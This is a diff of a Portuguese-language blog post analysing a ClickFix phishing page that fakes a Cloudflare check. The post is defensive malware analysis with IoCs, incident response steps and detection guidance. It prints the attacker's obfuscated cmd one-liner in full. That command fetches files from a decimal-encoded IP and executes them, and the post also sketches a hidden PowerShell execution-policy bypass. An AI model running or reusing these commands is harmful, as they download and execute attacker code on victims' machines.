@@ -3,8 +3,8 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>&quot;Verifique que você é humano&quot;: anatomia de um golpe ClickFix com falsa verificação da Cloudflare | t1lt45</title>
-    <meta name="description" content="Uma falsa verificação da Cloudflare que coloca um comando na área de transferência e convence a vítima a executá-lo no CMD. Análise do comando, IoCs e resposta.">
+    <title>&quot;Human Verification&quot;: anatomia de um ClickFix com fake Cloudflare | t1lt45</title>
+    <meta name="description" content="Uma fake verification da Cloudflare, um clipboard que eu não preenchi e um one-liner ofuscado esperando o meu Enter. Análise do comando, infection chain, IoCs e response.">
     <link rel="icon" type="image/svg+xml" href="/assets/img/favicon.svg">
     <link rel="stylesheet" href="/assets/css/style.css">
 </head>
@@ -25,24 +25,183 @@
 <a class="voltar" href="/achados/">&larr; achados</a>
 <article class="post">
     <header class="post-header">
-        <h1>&quot;Verifique que você é humano&quot;: anatomia de um golpe ClickFix com falsa verificação da Cloudflare</h1>
-        <div class="post-meta"><span class="post-date">2026-12-12</span><span class="badge badge-ameaca">ameaça</span><span class="badge badge-em-breve">em breve</span><span class="tags"><a class="tag" href="/tags/phishing/">#phishing</a><a class="tag" href="/tags/clickfix/">#clickfix</a><a class="tag" href="/tags/malware/">#malware</a><a class="tag" href="/tags/ioc/">#ioc</a></span></div>
+        <h1>&quot;Human Verification&quot;: anatomia de um ClickFix com fake Cloudflare</h1>
+        <div class="post-meta"><span class="post-date">2026-12-23</span><span class="badge badge-ameaca">ameaça</span><span class="leitura">7 min de leitura</span><span class="tags"><a class="tag" href="/tags/phishing/">#phishing</a><a class="tag" href="/tags/clickfix/">#clickfix</a><a class="tag" href="/tags/malware/">#malware</a><a class="tag" href="/tags/ioc/">#ioc</a></span></div>
     </header>
-<p class="spoiler-lead">Uma falsa verificação da Cloudflare que coloca um comando na área de transferência e convence a vítima a executá-lo no CMD. Análise do comando, IoCs e resposta.</p>
-<div class="spoiler">
-    <p class="spoiler-titulo">&gt; em breve</p>
-    <p>A análise completa está em revisão e chega aqui em breve.</p>
-    <p>O que vem por aí:</p>
-    <ul>
-        <li>1. O Phishing</li>
-        <li>2. O comando injetado</li>
-        <li>3. Cadeia de infecção (bem resumido)</li>
-        <li>4. O que esse tipo de ataque costuma entregar</li>
-        <li>5. Indicadores de Comprometimento (IoCs)</li>
-        <li>6. Se você executou o comando</li>
-        <li>7. Como se proteger</li>
-    </ul>
-</div>
+<p><em>Análise estática de um phishing encontrado em dezembro de 2026. Nenhum payload foi executado durante a análise.</em></p>
+<p>Era para ser só mais um "Verifying..." da Cloudflare, daqueles que a gente vê todo dia e nem lê. Só que, em vez do checkbox, esse abriu um pop-up com quatro passos: <strong>Win + R</strong>, <code>cmd</code>, <strong>Ctrl + V</strong>, <strong>Enter</strong>.</p>
+<p>O terceiro passo entregou tudo. Ctrl + V do quê? Eu não tinha copiado nada.</p>
+<p>Em vez de seguir os passos, fui ver o que estava no meu clipboard. Era isto:</p>
+<pre><code class="language-bat">set &quot;__VS_WIN_64BIT=true&quot;&amp; set s=rl&amp; set w=cu&amp; cd %tmp%&amp;&amp; call %w%%s% -sLo %tmp%\curandle.txt 1566454806/686?dOH6Vi&amp;&amp; call %w%%s% -sLo %tmp%\S484.ps1 1566454806/687?dOH6Vi&amp;&amp; for /f &quot;delim%SystemRoot:~-1,1%=&quot; %i in (curandle.txt) do %i
+</code></pre>
+<p>Um Enter de distância de rodar malware com as minhas próprias mãos.</p>
+<h2>TL;DR</h2>
+<ul>
+<li><strong>Técnica:</strong> ClickFix (também chamada de FakeCaptcha). A página coloca um comando no clipboard e convence a vítima a executá-lo.</li>
+<li><strong>Execução:</strong> <code>cmd.exe</code> &gt; <code>curl.exe</code> &gt; dois arquivos em <code>%TEMP%</code> &gt; PowerShell (provável).</li>
+<li><strong>Evasion:</strong> string splitting, IP em decimal e LOLBin (<code>curl.exe</code>).</li>
+<li><strong>Payload final:</strong> não confirmado. O stage 2 (<code>S484.ps1</code>) não foi obtido.</li>
+</ul>
+<hr />
+<h2>1. O phishing</h2>
+<p><img alt="Fake verification da Cloudflare pedindo Win+R, cmd, Ctrl+V e Enter" src="screenshot.png" /></p>
+<p>A página é bem feita, e cada detalhe tem uma função de social engineering:</p>
+<table>
+<thead>
+<tr>
+<th>Elemento</th>
+<th>Por que está ali</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Logo e cores da Cloudflare</td>
+<td>Brand impersonation: todo mundo já viu essa tela</td>
+</tr>
+<tr>
+<td>Widget "Verifying..." ao fundo</td>
+<td>Imita o Turnstile e passa a ideia de processo em andamento</td>
+</tr>
+<tr>
+<td>"Complete the steps below"</td>
+<td>Call to action: sem os passos, você não entra no site</td>
+</tr>
+<tr>
+<td>Ícones de teclas</td>
+<td>Transformam code execution em uma tarefa mecânica</td>
+</tr>
+<tr>
+<td>"Verification ID: 667348634142"</td>
+<td>Detalhe técnico fake, só para dar credibilidade</td>
+</tr>
+</tbody>
+</table>
+<p>E tem um deslize: a página diz que é o <code>cloudflare.com</code> que precisa verificar a conexão. No challenge real, aparece ali o domínio do site que você está tentando acessar.</p>
+<h3>Como o comando foi parar no clipboard?</h3>
+<p>Clipboard hijacking via JavaScript. O padrão nesse tipo de página é chamar <code>navigator.clipboard.writeText(...)</code> (ou o antigo <code>document.execCommand('copy')</code>) no primeiro clique do usuário. Como houve interação, o browser permite, e a vítima não vê o que foi copiado.</p>
+<hr />
+<h2>2. Abrindo o one-liner</h2>
+<p>À primeira vista parece lixo. Separando por partes, cada pedaço tem um motivo.</p>
+<h3><code>set "__VS_WIN_64BIT=true"</code>: o disfarce</h3>
+<p>O nome lembra as environment variables do Visual Studio, e nada no resto do comando usa essa variável. Minhas duas hipóteses: distrair quem lê rápido, ou servir de marker para o stage 2 confirmar que veio dessa chain, e não de uma sandbox.</p>
+<h3><code>set s=rl&amp; set w=cu</code>: string splitting</h3>
+<p><code>w</code> + <code>s</code> = <strong><code>curl</code></strong>. A palavra nunca aparece inteira no comando, o que atrapalha signatures simples e olhos desconfiados.</p>
+<h3><code>cd %tmp%</code>: o staging directory</h3>
+<p><code>C:\Users\&lt;user&gt;\AppData\Local\Temp</code>. Gravar ali não exige admin e, sendo bem sincero, quase NINGUÉM olha essa pasta.</p>
+<h3><code>call %w%%s% -sLo ...</code>: o download</h3>
+<ul>
+<li><strong><code>call</code></strong>: o CMD expande as variáveis <em>antes</em> de executar a linha. Como <code>w</code> e <code>s</code> são criadas nessa mesma linha, na primeira passada elas ainda não existem, e <code>%w%%s%</code> continua literal. O <code>call</code> força um segundo parse, e aí vira <code>curl</code>.</li>
+<li><strong><code>curl.exe</code></strong>: já vem no Windows 10 e 11. É Living off the Land: o atacante não precisa levar tool nenhuma.</li>
+<li><strong><code>-sLo</code></strong>: silent, segue redirects e grava em arquivo.</li>
+<li><strong><code>1566454806</code></strong>: é um IPv4 em decimal.</li>
+</ul>
+<p>A conta: 93×256³ + 94×256² + 52×256 + 22 = <code>1566454806</code>, ou seja, <strong><code>93.94.52[.]22</code></strong>. Ninguém bate o olho e reconhece um IP ali, e regex que procura <code>a.b.c.d</code> também não. Sem protocolo explícito, o <code>curl</code> vai de HTTP.</p>
+<p>O <code>/686?dOH6Vi</code> tem cara de campaign ID ou token. Isso permitiria ao servidor entregar o payload só para quem chega pela página e mandar algo inofensivo para researchers.</p>
+<p>São dois downloads: <code>curandle.txt</code> e <code>S484.ps1</code>.</p>
+<h3><code>for /f ... in (curandle.txt) do %i</code>: o trigger</h3>
+<p>Aqui está a parte mais esperta. <code>%SystemRoot:~-1,1%</code> pega o último caractere de <code>C:\Windows</code>, o <strong><code>s</code></strong>, e completa a palavra <code>delims</code>. Desofuscado:</p>
+<pre><code class="language-bat">for /f &quot;delims=&quot; %i in (curandle.txt) do %i
+</code></pre>
+<p>Traduzindo: leia cada linha do <code>.txt</code> e <strong>execute como comando</strong>.</p>
+<p>O <code>curandle.txt</code> não é texto, é a lista de comandos do atacante. O mais provável é que ele chame o <code>S484.ps1</code> com algo como <code>powershell -ExecutionPolicy Bypass -WindowStyle Hidden -File S484.ps1</code>. E, como essa lista fica no servidor, dá para trocar o comportamento a qualquer momento sem mexer no phishing.</p>
+<h3>Por que abrir o CMD e não colar direto no Win + R?</h3>
+<p>Muitas variantes de ClickFix colam direto no Run. Passar pelo <code>cmd</code> traz duas vantagens para o atacante:</p>
+<ul>
+<li><strong>escapa do limite de cerca de 260 caracteres</strong> da caixa Run;</li>
+<li><strong>deixa menos artefato</strong>: a registry key <code>RunMRU</code>, um dos primeiros lugares que o DFIR olha em casos de ClickFix, registra só <code>cmd</code>, e não o one-liner.</li>
+</ul>
+<hr />
+<h2>3. Infection chain</h2>
+<pre><code>Página fake da Cloudflare
+        │  JavaScript grava o comando no clipboard
+        ▼
+Vítima: Win+R → cmd → Ctrl+V → Enter
+        │
+        ▼
+curl.exe ──HTTP──► 93.94.52[.]22/686  → %TEMP%\curandle.txt  (comandos)
+curl.exe ──HTTP──► 93.94.52[.]22/687  → %TEMP%\S484.ps1      (stage 2)
+        │
+        ▼
+for /f executa cada linha de curandle.txt
+        │
+        ▼
+PowerShell executa S484.ps1 (provável)  →  payload final (não confirmado)
+</code></pre>
+<h2>4. E o que viria depois do Enter?</h2>
+<p>Aqui a minha análise para: não obtive o <code>S484.ps1</code>, então não vou cravar uma família. O que campanhas de ClickFix documentadas publicamente costumam entregar:</p>
+<ul>
+<li><strong>Infostealers</strong> (Lumma, Vidar, StealC): credentials, session cookies (session hijacking mesmo com 2FA), crypto wallets, tokens de Discord e Telegram;</li>
+<li><strong>RATs</strong> (NetSupport, AsyncRAT): acesso remoto à máquina;</li>
+<li><strong>Loaders</strong>: abrem a porta para outros malwares.</li>
+</ul>
+<h2>5. IoCs</h2>
+<table>
+<thead>
+<tr>
+<th>Tipo</th>
+<th>Valor</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>IP (payload delivery)</td>
+<td><code>93.94.52[.]22</code> (no comando: <code>1566454806</code>)</td>
+</tr>
+<tr>
+<td>URL</td>
+<td><code>hxxp://93.94.52[.]22/686?dOH6Vi</code></td>
+</tr>
+<tr>
+<td>URL</td>
+<td><code>hxxp://93.94.52[.]22/687?dOH6Vi</code></td>
+</tr>
+<tr>
+<td>File</td>
+<td><code>%TEMP%\curandle.txt</code></td>
+</tr>
+<tr>
+<td>File</td>
+<td><code>%TEMP%\S484.ps1</code></td>
+</tr>
+<tr>
+<td>Environment variable</td>
+<td><code>__VS_WIN_64BIT=true</code></td>
+</tr>
+<tr>
+<td>Behavior</td>
+<td><code>cmd.exe</code> &gt; <code>curl.exe</code> com destino em IP decimal</td>
+</tr>
+<tr>
+<td>Behavior</td>
+<td><code>for /f ... in (*.txt) do %i</code> executando conteúdo baixado</td>
+</tr>
+</tbody>
+</table>
+<h2>6. Response: "eu dei Enter, e agora?"</h2>
+<ol>
+<li><strong>Isole a máquina.</strong> Desligue o Wi-Fi e tire o cabo.</li>
+<li><strong>De outro dispositivo, limpo</strong>, troque as senhas (e-mail, banco e password manager primeiro), <strong>encerre todas as sessões ativas</strong> e mova suas criptos para wallets novas.</li>
+<li>Procure <code>%TEMP%\curandle.txt</code> e <code>%TEMP%\S484.ps1</code>. <strong>Não execute.</strong> Preserve uma cópia se for analisar.</li>
+<li>Cace persistence: <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code>, scheduled tasks (<code>schtasks /query /fo LIST /v</code>), <code>shell:startup</code> e serviços novos.</li>
+<li>Rode um full scan e o offline scan do Microsoft Defender (ou do seu AV).</li>
+<li>Na dúvida, <strong>formate</strong>.</li>
+</ol>
+<p>O passo 2 é o mais importante. Um infostealer pode levar suas credentials em segundos, e limpar a máquina não traz nada disso de volta.</p>
+<h2>7. Mitigação e detection</h2>
+<p><strong>Para todo mundo:</strong> nenhum CAPTCHA legítimo pede para abrir Run, CMD, PowerShell ou Terminal. Pediu, é golpe. Fecha a aba.</p>
+<p><strong>Para o Blue Team:</strong></p>
+<ul>
+<li><strong>Hardening:</strong> bloquear o Run via GPO para usuários comuns e restringir PowerShell com Constrained Language Mode e AppLocker/WDAC.</li>
+<li><strong>Detection:</strong> alertar para <code>curl.exe</code> ou <code>powershell.exe</code> com parent <code>cmd.exe</code> interativo e destino em IP direto, inclusive em decimal.</li>
+<li><strong>Hunting:</strong> <code>RunMRU</code> com <code>cmd</code> perto de um download via <code>curl.exe</code> para <code>%TEMP%</code>.</li>
+<li><strong>Web:</strong> content blocker no browser. ClickFix costuma chegar por WordPress comprometido e malvertising.</li>
+<li><strong>Awareness:</strong> mostre esse print para o seu time. Quem já viu uma vez reconhece na próxima.</li>
+</ul>
+<hr />
+<p>No fim, não teve exploit nem zero-day. O atacante só precisava que eu confiasse em uma tela que já vi mil vezes. Dessa vez, o que me salvou foi uma pergunta boba: <em>"Ctrl + V do quê?"</em></p>
+<p><em>Os IoCs estão defanged (<code>[.]</code>, <code>hxxp</code>) para evitar cliques acidentais.</em></p>
+<p><em>Termos técnicos como phishing, payload, clipboard e IoC foram mantidos em inglês, como são usados na comunidade de segurança.</em></p>
+<p><em>Agradecimento especial ao "strellas" por revisar o conteúdo aqui compartilhado, <code>tmj *-*</code> .</em></p>
 </article>
 </main>
 
